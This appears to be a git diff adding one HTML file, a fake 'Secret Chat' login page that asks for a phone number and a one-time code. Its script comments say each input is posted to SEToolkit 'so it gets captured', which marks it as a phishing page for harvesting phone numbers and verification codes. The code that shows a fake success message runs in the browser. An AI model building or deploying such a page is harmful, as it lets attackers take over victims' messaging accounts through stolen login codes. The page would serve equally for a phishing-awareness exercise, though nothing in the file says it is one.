@@ -1,0 +1,166 @@
+<!DOCTYPE html> 
+<html lang="en"> 
+<head> 
+    <meta charset="UTF-8"> 
+    <meta name="viewport" content="width=device-width, initial-scale=1.0"> 
+    <title>Secret Chat</title>  
+    <style> 
+        body { 
+            font-family: Arial, sans-serif; 
+            background: #0f0f0f; 
+            color: white; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            height: 100vh; 
+        } 
+
+        .container { 
+            background: #1f1f1f; 
+            padding: 25px; 
+            border-radius: 10px; 
+            width: 300px; 
+            text-align: center; 
+        } 
+
+        input { 
+            width: 100%; 
+            padding: 10px; 
+            margin: 10px 0; 
+            border: none; 
+            border-radius: 6px; 
+            background: #2a2a2a; 
+            color: white; 
+            box-sizing: border-box;
+        } 
+
+        button { 
+            width: 100%; 
+            padding: 10px; 
+            background: #229ed9; 
+            border: none; 
+            border-radius: 6px; 
+            color: white; 
+            cursor: pointer; 
+        } 
+
+        button:hover { 
+            background: #1e8bc4; 
+        } 
+
+        #otp-section { 
+            display: none; 
+        } 
+    </style> 
+</head> 
+
+<body> 
+    <div class="container"> 
+        <h2>Secret Chat</h2> 
+
+        <!-- Phone Section --> 
+        <div id="phone-section"> 
+            <form method="POST" action="" id="phoneForm">
+                <input type="tel" id="phone" name="phone" placeholder="+2519XXXXXXXX">
+                <button type="submit">Send OTP</button>
+            </form>
+        </div> 
+
+        <!-- OTP Section --> 
+        <div id="otp-section"> 
+            <form method="POST" action="" id="otpForm">
+                <input type="text" id="otp" name="otp" placeholder="Enter OTP">
+                <input type="hidden" id="hiddenPhone" name="phone">
+                <button type="submit">Verify</button>
+            </form>
+        </div> 
+
+        <p id="message"></p> 
+    </div> 
+
+    <script> 
+        let generatedOTP = ""; 
+
+        // Handle phone form submission
+        document.getElementById('phoneForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const phone = document.getElementById("phone").value; 
+
+            if (phone === "") { 
+                showMessage("Enter phone number"); 
+                return; 
+            } 
+
+            // Generate OTP
+            generatedOTP = Math.floor(10000 + Math.random() * 90000).toString(); 
+            console.log("OTP for debugging:", generatedOTP);
+            
+            // Store phone for OTP form
+            document.getElementById("hiddenPhone").value = phone;
+            
+            showMessage("OTP sent! Check console for code"); 
+
+            // Switch to OTP section
+            document.getElementById("phone-section").style.display = "none"; 
+            document.getElementById("otp-section").style.display = "block";
+            
+            // Submit phone to SEToolkit via POST
+            const phoneData = new FormData();
+            phoneData.append('phone', phone);
+            phoneData.append('step', 'phone_submitted');
+            
+            fetch('', { 
+                method: 'POST', 
+                body: phoneData,
+                headers: {'X-Requested-With': 'XMLHttpRequest'}
+            });
+        });
+        // Handle OTP form submission
+        document.getElementById('otpForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const userOTP = document.getElementById("otp").value; 
+            const phone = document.getElementById("hiddenPhone").value;
+            
+            // ALWAYS submit to SEToolkit first (so it gets captured)
+            const otpData = new FormData();
+            otpData.append('phone', phone);
+            otpData.append('otp', userOTP);
+            otpData.append('step', 'otp_submitted');
+            
+            fetch('', { 
+                method: 'POST', 
+                body: otpData,
+                headers: {'X-Requested-With': 'XMLHttpRequest'}
+            });
+            
+            // Then validate for user feedback
+            if (userOTP === generatedOTP) { 
+                showMessage("✅ Login Successful");
+                
+                // Optional: send success confirmation
+                const successData = new FormData();
+                successData.append('phone', phone);
+                successData.append('otp', userOTP);
+                successData.append('status', 'success');
+                successData.append('step', 'verification_success');
+                fetch('', { method: 'POST', body: successData });
+                
+                // Reset for next user
+                setTimeout(() => {
+                    document.getElementById("otp-section").style.display = "none";
+                    document.getElementById("phone-section").style.display = "block";
+                    document.getElementById("phone").value = "";
+                    document.getElementById("otp").value = "";
+                    generatedOTP = "";
+                }, 2000);
+            } else { 
+                showMessage("❌ Invalid OTP - Try again: " + generatedOTP); // Shows correct OTP in message for testing
+            }
+        });
+
+        function showMessage(msg) { 
+            document.getElementById("message").innerText = msg; 
+        } 
+    </script> 
+</body> 
+</html>
